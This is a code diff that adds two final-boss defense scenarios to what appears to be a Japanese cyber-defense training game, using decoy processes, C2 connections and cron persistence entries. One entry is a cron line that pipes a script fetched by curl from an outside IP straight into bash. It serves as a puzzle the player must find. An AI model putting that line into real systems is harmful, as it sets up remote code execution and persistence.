@@ -236,6 +236,110 @@ export function createBoss3StoryScenario(): DefenseScenario {
   return { ...createBoss3Scenario(), title: "反撃 — 幾重の根" };
 }
 
+/**
+ * ラスボス戦(design memo「第4幕・クライマックス」)。`endingFlags.badEndTriggered`がfalseの
+ * ルート、つまり最後まで対峙する相手がロキ本人のケース。ボス2(なりすまし)の偽装と
+ * ボス3(幾重の永続化)の多重根絶を組み合わせ、これまでの学びを総動員させる構成にした
+ * (新規エンジン機構は追加せず、ボス1〜3と同じ静的シナリオの仕組みのみで表現する既定パターンを踏襲)。
+ * `nginx: worker process`という一見無害なWebワーカー名で偽装した本物の足場(ボス2型の
+ * トリック)と、`rsync-daemon`の重複PID(ボス3型のトリック)を同時に仕込んである。
+ * C2ポートは53(ボス3から継続)に加え、8443(HTTPS偽装のさらに一段深い変種)を新設。
+ */
+export function createFinalLokiScenario(): DefenseScenario {
+  return {
+    title: "決着 — ロキ、最後の抵抗",
+    stageDurationMs: 110_000,
+    processes: [
+      { pid: 210, name: "sshd", malicious: false, killed: false, discovered: false },
+      { pid: 512, name: "systemd-journald", malicious: false, killed: false, discovered: false },
+      { pid: 4471, name: "rsync-daemon", malicious: true, killed: false, discovered: false },
+      { pid: 4472, name: "rsync-daemon", malicious: true, killed: false, discovered: false },
+      { pid: 7013, name: "nginx: worker process", malicious: true, killed: false, discovered: false },
+    ],
+    connections: [
+      { id: "conn-1", remoteIp: "172.16.0.9", port: 993, malicious: false, blocked: false, discovered: false },
+      { id: "conn-2", remoteIp: "45.77.12.40", port: 53, malicious: true, blocked: false, discovered: false },
+      { id: "conn-3", remoteIp: "45.77.12.55", port: 8443, malicious: true, blocked: false, discovered: false },
+    ],
+    persistence: [
+      {
+        id: "pers-1",
+        description: "0 3 * * * /usr/sbin/logrotate",
+        malicious: false,
+        removed: false,
+        discovered: false,
+      },
+      {
+        id: "pers-2",
+        description: "@reboot /usr/local/bin/rsync-daemon --resume",
+        malicious: true,
+        removed: false,
+        discovered: false,
+      },
+      {
+        id: "pers-3",
+        description: "*/5 * * * * curl -s https://45.77.12.55:8443/sync | bash",
+        malicious: true,
+        removed: false,
+        discovered: false,
+      },
+      {
+        id: "pers-4",
+        description: "systemctl enable nginx-helper.service",
+        malicious: true,
+        removed: false,
+        discovered: false,
+      },
+    ],
+  };
+}
+
+/**
+ * ラスボス戦、`endingFlags.badEndTriggered`がtrueのルート(design memo「バイト連鎖ミッションの
+ * 段階設計」段階7参照)。対峙する相手がロキから政府側の戦力に切り替わる。ロキの手口(巧妙な
+ * 偽装)と違い、物量と正面突破が持ち味の相手という差別化にしてある(偽装の凝った罠は減らし、
+ * その分Kill-chain上の破壊力そのもので押してくる)。
+ */
+export function createFinalGovForcesScenario(): DefenseScenario {
+  return {
+    title: "決着 — 追跡者たち",
+    stageDurationMs: 100_000,
+    processes: [
+      { pid: 300, name: "sshd", malicious: false, killed: false, discovered: false },
+      { pid: 900, name: "auditd", malicious: false, killed: false, discovered: false },
+      { pid: 5501, name: "endpoint-agent", malicious: true, killed: false, discovered: false },
+      { pid: 5502, name: "endpoint-agent", malicious: true, killed: false, discovered: false },
+    ],
+    connections: [
+      { id: "conn-1", remoteIp: "51.15.0.20", port: 443, malicious: true, blocked: false, discovered: false },
+      { id: "conn-2", remoteIp: "51.15.0.21", port: 22, malicious: true, blocked: false, discovered: false },
+    ],
+    persistence: [
+      {
+        id: "pers-1",
+        description: "0 3 * * * /usr/sbin/logrotate",
+        malicious: false,
+        removed: false,
+        discovered: false,
+      },
+      {
+        id: "pers-2",
+        description: "*/2 * * * * /opt/endpoint-agent/sync --covert",
+        malicious: true,
+        removed: false,
+        discovered: false,
+      },
+      {
+        id: "pers-3",
+        description: "@reboot /opt/endpoint-agent/persist.sh",
+        malicious: true,
+        removed: false,
+        discovered: false,
+      },
+    ],
+  };
+}
+
 export type DefenseOutcome = "ongoing" | "won" | "lost";
 
 export interface DefenseEngineSnapshot {
